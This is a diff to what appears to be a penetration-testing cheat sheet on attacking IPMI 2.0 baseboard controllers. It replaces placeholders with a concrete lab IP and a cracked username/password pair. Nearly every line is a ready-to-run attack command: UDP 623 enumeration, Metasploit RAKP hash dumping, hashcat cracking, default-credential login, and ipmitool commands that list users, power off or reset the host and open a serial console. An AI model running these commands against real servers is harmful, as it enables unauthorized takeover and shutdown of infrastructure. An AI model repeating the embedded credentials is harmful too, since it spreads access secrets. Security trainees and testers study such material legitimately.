@@ -23,11 +23,11 @@ Exploit weak authentication in IPMI 2.0 (RAKP protocol) to retrieve password has
 
 ```bash
 # Nmap Service & Script Scan
-nmap -sU -p 623 --script ipmi-version,ipmi-cipher-zero <TARGET_IP> -oA ipmi_enum
+nmap -sU -p 623 --script ipmi-version,ipmi-cipher-zero 172.16.5.25 -oA ipmi_enum
 
 # Metasploit Version Scan
 use auxiliary/scanner/ipmi/ipmi_version
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 run
 ```
 
@@ -37,7 +37,7 @@ run
 
 ```bash
 # Check if port is responsive
-nc -nvu <TARGET_IP> 623
+nc -nvu 172.16.5.25 623
 ```
 
 > [!CHECK]  
@@ -90,7 +90,7 @@ nc -nvu <TARGET_IP> 623
 ### CHECK
 
 ```bash
-nmap -sU -p 623 --script ipmi-cipher-zero <TARGET_IP>
+nmap -sU -p 623 --script ipmi-cipher-zero 172.16.5.25
 # Output: VULNERABLE: IPMI 2.0 RAKP Authentication Remote Password Hash Retrieval
 ```
 
@@ -99,7 +99,7 @@ nmap -sU -p 623 --script ipmi-cipher-zero <TARGET_IP>
 ```bash
 # Metasploit Module
 use auxiliary/scanner/ipmi/ipmi_dumphashes
-set RHOSTS <TARGET_IP>
+set RHOSTS 172.16.5.25
 set OUTPUT_HASHCAT_FILE ipmi_hashes.txt
 run
 ```
@@ -144,21 +144,21 @@ Use cracked credentials with **Vector 3**.
 
 ```bash
 # Test connection
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> chassis status
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 chassis status
 ```
 
 ### EXPLOIT
 
 ```bash
 # List Users
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> user list
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 user list
 
 # Power Control
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> power off
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> power reset
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 power off
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 power reset
 
 # Serial Over LAN (Console Access)
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> sol activate
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 sol activate
 ```
 
 > [!WARNING]  
@@ -180,7 +180,7 @@ ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> sol activate
 # ADMIN:ADMIN
 # user:user
 
-ipmitool -I lanplus -H <TARGET_IP> -U admin -P admin chassis status
+ipmitool -I lanplus -H 172.16.5.25 -U admin -P admin chassis status
 ```
 
 ---
@@ -191,10 +191,10 @@ After exploitation:
 
 ```bash
 # Verify access level
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> user summary
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 user summary
 
 # Verify power state
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> power status
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 power status
 ```
 
 > [!SUCCESS]  
@@ -209,7 +209,7 @@ ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> power status
 
 ```bash
 # Remove backdoor user (if created)
-ipmitool -I lanplus -H <TARGET_IP> -U <USER> -P <PASS> user disable <ID>
+ipmitool -I lanplus -H 172.16.5.25 -U forend -P Klmcargo2 user disable <ID>
 ```
 
 ---
@@ -232,11 +232,11 @@ IPMI ATTACKS
 
 |Goal|Command|
 |---|---|
-|Version Scan|`nmap -sU -p 623 --script ipmi-version <IP>`|
-|Cipher Zero|`nmap -sU -p 623 --script ipmi-cipher-zero <IP>`|
+|Version Scan|`nmap -sU -p 623 --script ipmi-version 172.16.5.25`|
+|Cipher Zero|`nmap -sU -p 623 --script ipmi-cipher-zero 172.16.5.25`|
 |Dump Hashes|`msf > use auxiliary/scanner/ipmi/ipmi_dumphashes`|
 |Crack Hash|`hashcat -m 7300 hashes.txt rockyou.txt`|
-|Test Creds|`ipmitool -I lanplus -H <IP> -U u -P p chassis status`|
+|Test Creds|`ipmitool -I lanplus -H 172.16.5.25 -U u -P p chassis status`|
 |List Users|`ipmitool ... user list`|
 |Power Off|`ipmitool ... power off`|
 |Console|`ipmitool ... sol activate`|
